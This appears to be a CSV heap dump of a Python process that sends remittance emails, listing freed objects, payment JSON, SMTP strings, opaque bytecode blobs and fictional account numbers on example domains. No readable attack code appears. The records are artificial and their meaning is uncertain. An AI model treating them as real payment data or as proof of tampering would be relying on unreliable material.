+0,180,python.exe,3.9.13,0x27cdb8267b0,free,pymalloc,320,bytes,"b'e\\x00Z\\x01d\\x00Z\\x02d@d\\x03d\\x04\\x84\\x01Z\\x03d\\x05d\\x06\\x84\\x00Z\\x04d\\x07d\\x08\\x84\\x00Z\\x05d\\td\\n\\x84\\x00Z\\x06d\\x0bd\\x0c\\x84\\x00Z\\x07\\x87\\x00f\\x01d\\rd\\x0e\\x84\\x08Z\\x08\\x87\\x00f\\x01d\\x0fd\\x10\\x84\\x08Z\\td\\x11d\\x12\\x84\\x00Z\\nd\\x13d\\x14\\x84\\x00Z\\x0bdAd\\x15d\\x16\\x84\\x01Z\\x0cd\\x17d\\x18\\x84\\x00Z\\rd\\x19d\\x1a\\x84\\x00Z\\x0ed\\x1bd\\x1c\\x84\\x00Z\\x0fd\\x1dd\\x1e\\x84\\x00Z\\x10d\\x1fd \\x84\\x00Z\\x11d!d""\\x84\\x00Z\\x12d#d$\\x84\\x00Z\\x13d%d&\\x84\\x00Z\\x14dBd(d)\\x84\\x01Z\\x15dCd*d+\\x84\\x01Z\\x16dD\\x87\\x00f\\x01d,d-\\x84\\tZ\\x17d.d/\\x84\\x00Z\\x18d0d1\\x84\\x00Z\\x19d2d3\\x84\\x00Z\\x1adEd4d5\\x84\\x01Z\\x1bd6d7\\x84\\x00Z\\x1cd8d9\\x84\\x00Z\\x1dd:d;\\x84\\x00Z\\x1ed<d=\\x84\\x00Z\\x1fd>d?\\x84\\x00Z \\x87\\x00\\x04\\x00Z!S\\x00'"
+0,180,python.exe,3.9.13,0x27cdb826b70,free,pymalloc,320,bytes,"b'{""pay_id"": ""PAY-104223"", ""invoice_id"": ""INV-87965"", ""vendor_id"": ""V-2287"", ""account"": ""ACCT 2554-5849-6158"", ""remit_email"": ""ap@rookwood-couriers.example"", ""amount"": ""2099.90"", ""currency"": ""EUR"", ""status"": ""paid"", ""reason"": """", ""batch"": ""batch-004.csv"", ""ts"": 1798092214.9451447}'"
+0,180,python.exe,3.9.13,0x27cdb872040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb8725b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb872b20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdb8773c0,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb87df40,dead,pymalloc,160,tuple,len=14
+0,180,python.exe,3.9.13,0x27cdb882200,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb882580,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb882900,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb882c80,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb885220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb8855e0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb885d60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdb88a700,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb893900>
+0,180,python.exe,3.9.13,0x27cdb88d340,dead,pymalloc,48,tuple,len=1 [0]=<0x27cdb89bdc0>
+0,180,python.exe,3.9.13,0x27cdb88d490,free,pymalloc,48,BufferedSubFile,
+0,180,python.exe,3.9.13,0x27cdb88d700,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb88d940,free,pymalloc,48,FeedParser,
+0,180,python.exe,3.9.13,0x27cdb88d9c0,free,pymalloc,48,_io.IncrementalNewlineDecoder,
+0,180,python.exe,3.9.13,0x27cdb88da60,free,pymalloc,48,Parser,
+0,180,python.exe,3.9.13,0x27cdb88dc00,free,pymalloc,48,_io.IncrementalNewlineDecoder,
+0,180,python.exe,3.9.13,0x27cdb88de80,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb890180,free,pymalloc,112,str,'mail FROM:<accounts-payable@corp.internal> size=305'
+0,180,python.exe,3.9.13,0x27cdb8905f0,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb890660,dead,pymalloc,112,tuple,len=8
+0,180,python.exe,3.9.13,0x27cdb890740,free,pymalloc,112,_MIMEVersionHeader,
+0,180,python.exe,3.9.13,0x27cdb8907b0,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb890900,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb8909e0,free,pymalloc,112,_ContentTypeHeader,
+0,180,python.exe,3.9.13,0x27cdb890a50,dead,pymalloc,112,tuple,len=9
+0,180,python.exe,3.9.13,0x27cdb890ac0,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb890b30,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb890eb0,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb890f20,free,pymalloc,112,WhiteSpaceTerminal,
+0,180,python.exe,3.9.13,0x27cdb890f90,free,pymalloc,112,ValueTerminal,
+0,180,python.exe,3.9.13,0x27cdb891080,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb8916c0>
+0,180,python.exe,3.9.13,0x27cdb8910c0,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891700>
+0,180,python.exe,3.9.13,0x27cdb891100,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891b40>
+0,180,python.exe,3.9.13,0x27cdb891580,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb8910c0>
+0,180,python.exe,3.9.13,0x27cdb8916c0,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891580>
+0,180,python.exe,3.9.13,0x27cdb891700,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb893a00>
+0,180,python.exe,3.9.13,0x27cdb8918c0,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891d40>
+0,180,python.exe,3.9.13,0x27cdb891900,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891e00>
+0,180,python.exe,3.9.13,0x27cdb891b00,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdd5e2480>
+0,180,python.exe,3.9.13,0x27cdb891b40,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891b80>
+0,180,python.exe,3.9.13,0x27cdb891b80,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb8918c0>
+0,180,python.exe,3.9.13,0x27cdb891d40,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdd5ddc00>
+0,180,python.exe,3.9.13,0x27cdb891e00,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdd67f900>
+0,180,python.exe,3.9.13,0x27cdb893900,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891100>
+0,180,python.exe,3.9.13,0x27cdb893a00,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb88a700>
+0,180,python.exe,3.9.13,0x27cdb893dc0,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb893f00>
+0,180,python.exe,3.9.13,0x27cdb893f00,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891080>
+0,180,python.exe,3.9.13,0x27cdb89b070,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb89b610,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb89b640,free,pymalloc,48,SocketIO,
+0,180,python.exe,3.9.13,0x27cdb89b9f0,dead,pymalloc,48,BaseHeader,
+0,180,python.exe,3.9.13,0x27cdb89bdc0,dead,pymalloc,48,tuple,len=1 [0]=<0x27cdd667670>
+0,180,python.exe,3.9.13,0x27cdb89c040,dead,pymalloc,48,tuple,len=1 [0]=<0x27cdb88d340>
+0,180,python.exe,3.9.13,0x27cdb89c0a0,dead,pymalloc,48,tuple,len=1 [0]=<0x27cdb89c040>
+0,180,python.exe,3.9.13,0x27cdb89c160,free,pymalloc,48,method-wrapper,
+0,180,python.exe,3.9.13,0x27cdb89c790,free,pymalloc,48,HTTPMessage,
+0,180,python.exe,3.9.13,0x27cdb89cc40,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb89ccd0,free,pymalloc,48,Address,
+0,180,python.exe,3.9.13,0x27cdb8a6670,dead,pymalloc,176,tuple,len=16
+0,180,python.exe,3.9.13,0x27cdb8a8030,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb8a8210,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb8a8580,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb8ad040,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8ad140,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8ad180,dead,pymalloc,64,list,len=12
+0,180,python.exe,3.9.13,0x27cdb8ad200,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb8ad300,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb8ad480,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8ae760,dead,pymalloc,96,tuple,len=7 [0]=<0x27cdd7bcb20>
+0,180,python.exe,3.9.13,0x27cdb8bc1c0,dead,pymalloc,128,tuple,len=11 [0]=<0x27cdb8bcf40>
+0,180,python.exe,3.9.13,0x27cdb8bc740,dead,pymalloc,128,tuple,len=10 [0]=<0x27cdbd59dc0>
+0,180,python.exe,3.9.13,0x27cdb8bcc40,dead,pymalloc,128,tuple,len=10 [0]=<0x27cdb8bc740>
+0,180,python.exe,3.9.13,0x27cdb8bcf40,dead,pymalloc,128,tuple,len=11
+0,180,python.exe,3.9.13,0x27cdb8c4b80,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8c4c00,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb8c4dc0,dead,pymalloc,64,list,len=1
+0,180,python.exe,3.9.13,0x27cdb8c4e00,dead,pymalloc,64,list,len=1
+0,180,python.exe,3.9.13,0x27cdb8c4e80,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb8c4ec0,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdb8c4f00,dead,pymalloc,64,list,len=1
+0,180,python.exe,3.9.13,0x27cdb8c4f40,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8c4f80,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8d41f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb8d4dc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdb8d5040,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d5230,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d5610,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d5dd0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7040,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7230,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7420,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7610,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7800,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d79f0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7be0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d7dd0,dead,pymalloc,496,frame,
+0,180,python.exe,3.9.13,0x27cdb8d80d0,free,pymalloc,144,function,name=<0x0>
+0,180,python.exe,3.9.13,0x27cdb8dbdf0,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdb8e1640,dead,pymalloc,64,dict,ma_used=2
+0,180,python.exe,3.9.13,0x27cdb8e4040,dead,pymalloc,112,tuple,len=8 [0]=<0x27cdb890660>
+0,180,python.exe,3.9.13,0x27cdb8e4c10,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdb8e7680,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8e7700,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8e77c0,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdb8e9360,dead,pymalloc,160,tuple,len=15
+0,180,python.exe,3.9.13,0x27cdb8ec6b0,free,pymalloc,64,str,"'""batch""'"
+0,180,python.exe,3.9.13,0x27cdb8ef070,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb8ef2b0,free,pymalloc,48,list_iterator,
+0,180,python.exe,3.9.13,0x27cdb90a3c0,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb90a740,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb90ac80,dead,pymalloc,448,frame,
+0,180,python.exe,3.9.13,0x27cdb929040,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb9291e0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb929380,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb929520,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb9296c0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb929860,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb929a00,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb929ba0,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdb929d40,dead,pymalloc,416,frame,
+0,180,python.exe,3.9.13,0x27cdbd38580,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdbd4a0c0,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdbd4a400,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdbd4b470,dead,pymalloc,32,_hashlib.HMAC,
+0,180,python.exe,3.9.13,0x27cdbd4cec0,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdbd4eab0,free,pymalloc,336,bytes,"b'From: accounts-payable@corp.internal\\r\\nTo: ap@thornaby-glass.example\\r\\nSubject: Remittance advice PAY-104219\\r\\nContent-Type: text/plain; charset=""utf-8""\\r\\nContent-Transfer-Encoding: 7bit\\r\\nMIME-Version: 1.0\\r\\n\\r\\nPayment PAY-104219 for invoice INV-87955\\r\\nAmount: 574.20 USD\\r\\nCredited to: ACCT 8391-9984-8870\\r\\n.'"
+0,180,python.exe,3.9.13,0x27cdbd4f040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdbd4fb20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdbd4fcf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdbd59dc0,dead,pymalloc,128,tuple,len=10
+0,180,python.exe,3.9.13,0x27cdbd5e1f0,dead,pymalloc,144,tuple,len=12 [0]=<0x27cdd5e38b0>
+0,180,python.exe,3.9.13,0x27cdbd68f40,dead,pymalloc,64,list,len=111
+0,180,python.exe,3.9.13,0x27cdbd6a8b0,dead,pymalloc,144,tuple,len=13 [0]=<0x27cdd5e3670>
+0,180,python.exe,3.9.13,0x27cdbd6b2c0,dead,pymalloc,64,list,len=3 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdbd6e040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6e3a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6e700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6e8b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6ea60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6ec10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6edc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdbd6f040,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6f220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6f400,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6f5e0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6f7c0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6f9a0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6fb80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd6fd60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdbd7c640,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdbd7ca40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdbd7cc40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdbd83400,dead,pymalloc,48,tuple,len=1 [0]=<0x27cdd667940>
+0,180,python.exe,3.9.13,0x27cdbd83490,free,pymalloc,48,Group,
+0,180,python.exe,3.9.13,0x27cdbd85db0,free,pymalloc,48,bytes,b'Decimal'
+0,180,python.exe,3.9.13,0x27cdbd85de0,free,pymalloc,48,bytes,"b'""250000.00""'"
+0,180,python.exe,3.9.13,0x27cdbd886d0,dead,pymalloc,112,tuple,len=8 [0]=<0x27cdb8e4040>
+0,180,python.exe,3.9.13,0x27cdbd8b8c0,dead,pymalloc,128,tuple,len=11 [0]=<0x27cdb8bc1c0>
+0,180,python.exe,3.9.13,0x27cdbd8ca90,free,pymalloc,240,tuple,len=24 [0]='decimal'
+0,180,python.exe,3.9.13,0x27cdbd8cc60,free,pymalloc,240,bytes,b'd\\x00d\\x01l\\x00Z\\x00d\\x00d\\x01l\\x01Z\\x02d\\x00d\\x01l\\x03Z\\x03d\\x00d\\x01l\\x04Z\\x04d\\x00d\\x01l\\x05Z\\x05e\\x05j\\x06d\\x02\\x19\\x00Z\\x07e\\x05j\\x06d\\x03\\x19\\x00Z\\x08e\\x05j\\x06d\\x04\\x19\\x00Z\\td\\x05d\\x06\\x84\\x00Z\\ne\\x07j\\x0b\\xa0\\x0ce\\n\\xa1\\x01\\x01\\x00e\\tj\\rj\\x0ed\\x07\\x19\\x00Z\\x0fd\\x08e\\x0fd\\t<\\x00d\\ne\\x0fd\\x0b<\\x00e\\x04j\\x10e\\tj\\rj\\x11d\\x0cd\\r\\x8d\\x02Z\\x12e\\x12\\xa0\\x13d\\x0ee\\x0fd\\t\\x19\\x00e\\x0fd\\x0b\\x19\\x00d\\x07f\\x03\\xa1\\x02\\x01\\x00e\\x12\\xa0\\x14\\xa1\\x00\\x01\\x00e\\x12\\xa0\\x15\\xa1\\x00\\x01\\x00e\\x00\\xa0\\x16d\\x0f\\xa1\\x01e\\x08_\\x17d\\x01S\\x00'
+0,180,python.exe,3.9.13,0x27cdbd90150,free,pymalloc,288,bytes,"b'From: accounts-payable@corp.internal\\r\\nTo: ap@calderwren-suppiles.example\\r\\nSubject: Remittance advice PAY-104220\\r\\nContent-Type: text/plain; charset=""utf-8""\\r\\nContent-Transfer-Encoding: 7bit\\r\\nMIME-Version: 1.0\\r\\n\\r\\nand quoted pairs decoded.\\n    '"
+0,180,python.exe,3.9.13,0x27cdbd904b0,free,pymalloc,288,bytes,"b'"""""" obs-route = obs-domain-list "":""\\n        obs-domain-list = *(CFWS / "","") ""@"" domain *("","" [CFWS] [""@"" domain])\\n\\n        Returns an obs-route token with the appropriate sub-tokens (that is,\\n        there is no obs-domain-list in the parse tree).\\n    """"""'"
+0,180,python.exe,3.9.13,0x27cdbd905e0,free,pymalloc,288,tuple,len=31 [0]='TokenList'
+0,180,python.exe,3.9.13,0x27cdbd9e2f0,free,pymalloc,352,bytes,"b'From: accounts-payable@corp.internal\\r\\nTo: ap@rookwood-couriers.example\\r\\nSubject: Remittance advice PAY-104223\\r\\nContent-Type: text/plain; charset=""utf-8""\\r\\nContent-Transfer-Encoding: 7bit\\r\\nMIME-Version: 1.0\\r\\n\\r\\nPayment PAY-104223 for invoice INV-87965\\r\\nAmount: 2099.90 EUR\\r\\nCredited to: ACCT 2554-5849-6158\\r\\n'"
+0,180,python.exe,3.9.13,0x27cdbd9e5b0,free,pymalloc,352,bytes,"b'From: accounts-payable@corp.internal\\r\\nTo: ap@rookwood-couriers.example\\r\\nSubject: Remittance advice PAY-104223\\r\\nContent-Type: text/plain; charset=""utf-8""\\r\\nContent-Transfer-Encoding: 7bit\\r\\nMIME-Version: 1.0\\r\\n\\r\\nPayment PAY-104223 for invoice INV-87965\\r\\nAmount: 2099.90 EUR\\r\\nCredited to: ACCT 2554-5849-6158\\r\\n.'"
+0,180,python.exe,3.9.13,0x27cdbd9e710,free,pymalloc,352,bytes,"b'From: accounts-payable@corp.internal\\r\\nTo: ap@rookwood-couriers.example\\r\\nSubject: Remittance advice PAY-104223\\r\\nContent-Type: text/plain; charset=""utf-8""\\r\\nContent-Transfer-Encoding: 7bit\\r\\nMIME-Version: 1.0\\r\\n\\r\\nPayment PAY-104223 for invoice INV-87965\\r\\nAmount: 2099.90 EUR\\r\\nCredited to: ACCT 2554-5849-6158\\r\\n.\\r\\n'"
+0,180,python.exe,3.9.13,0x27cdbda49a0,dead,pymalloc,160,tuple,len=14 [0]=<0x27cdb87df40>
+0,180,python.exe,3.9.13,0x27cdbda4b80,dead,pymalloc,160,tuple,len=14 [0]=<0x27cdbda49a0>
+0,180,python.exe,3.9.13,0x27cdbda4cc0,dead,pymalloc,160,tuple,len=14 [0]=<0x27cdbda4b80>
+0,180,python.exe,3.9.13,0x27cdbda4ea0,dead,pymalloc,160,tuple,len=14 [0]=<0x27cdbda4cc0>
+0,180,python.exe,3.9.13,0x27cdbdabec0,dead,pymalloc,64,dict,ma_used=6
+0,180,python.exe,3.9.13,0x27cdbdac120,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdbdac810,free,pymalloc,80,builtin_function_or_method,
+0,180,python.exe,3.9.13,0x27cdbdb1e40,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdbdd8790,dead,pymalloc,32,range_iterator,
+0,180,python.exe,3.9.13,0x27cdbdebf80,dead,pymalloc,80,BuiltinImporter,
+0,180,python.exe,3.9.13,0x27cdd5d1e40,free,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdd5d2600,dead,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdd5d2780,free,pymalloc,64,method,
+0,180,python.exe,3.9.13,0x27cdd5d29c0,dead,pymalloc,64,dict,ma_used=2
+0,180,python.exe,3.9.13,0x27cdd5d2a30,free,pymalloc,64,str,'content-length'
+0,180,python.exe,3.9.13,0x27cdd5ddc00,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891900>
+0,180,python.exe,3.9.13,0x27cdd5df030,free,pymalloc,112,str,'mail FROM:<accounts-payable@corp.internal> size=305\\r\\n'
+0,180,python.exe,3.9.13,0x27cdd5df190,free,pymalloc,112,WhiteSpaceTerminal,
+0,180,python.exe,3.9.13,0x27cdd5df200,free,pymalloc,112,Terminal,
+0,180,python.exe,3.9.13,0x27cdd5df270,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5df2e0,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5df350,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5df3c0,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5df430,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5df4a0,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5df510,free,pymalloc,112,generator,
+0,180,python.exe,3.9.13,0x27cdd5e2480,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb893dc0>
+0,180,python.exe,3.9.13,0x27cdd5e24c0,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdb891b00>
+0,180,python.exe,3.9.13,0x27cdd5e2500,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdd5e24c0>
+0,180,python.exe,3.9.13,0x27cdd5e25c0,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdd5e2500>
+0,180,python.exe,3.9.13,0x27cdd5e2600,dead,pymalloc,64,tuple,len=2 [0]=<0x27cdd5e25c0>
+0,180,python.exe,3.9.13,0x27cdd5e3670,dead,pymalloc,144,tuple,len=13
+0,180,python.exe,3.9.13,0x27cdd5e38b0,dead,pymalloc,144,tuple,len=12
+0,180,python.exe,3.9.13,0x27cdd5e4040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e4210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e43e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e45b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e4780,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e4950,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e4b20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e4cf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5e5040,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e5220,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e5400,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e55e0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e57c0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e59a0,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e5b80,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e5d60,dead,pymalloc,480,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6040,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6240,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6440,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6640,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6840,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6a40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e6c40,dead,pymalloc,512,frame,
+0,180,python.exe,3.9.13,0x27cdd5e7680,dead,pymalloc,64,list,len=1 [0]=<0x1>
+0,180,python.exe,3.9.13,0x27cdd5e7740,free,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdd5e7b40,free,pymalloc,64,list,len=6 [0]='strict'
+0,180,python.exe,3.9.13,0x27cdd5e7f40,free,pymalloc,64,list,len=0
+0,180,python.exe,3.9.13,0x27cdd5e8040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e81f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e83a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e8550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e8700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e88b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e8a60,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e8c10,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e8dc0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5e9ee0,dead,pymalloc,80,ConfigStreamHandler,
+0,180,python.exe,3.9.13,0x27cdd5eea80,dead,pymalloc,64,list,len=1 [0]=<0x27cde07ac30>
+0,180,python.exe,3.9.13,0x27cdd5eec70,free,pymalloc,64,str,'*.csv'
+0,180,python.exe,3.9.13,0x27cdd5eee30,free,pymalloc,64,str,'inbox'
+0,180,python.exe,3.9.13,0x27cdd5ef040,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5ef210,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5ef3e0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5ef5b0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5ef780,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5ef950,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5efb20,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5efcf0,dead,pymalloc,464,frame,
+0,180,python.exe,3.9.13,0x27cdd5f0040,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5f01f0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5f03a0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5f0550,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5f0700,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5f08b0,dead,pymalloc,432,frame,
+0,180,python.exe,3.9.13,0x27cdd5f0a60,dead,pymalloc,432,frame,
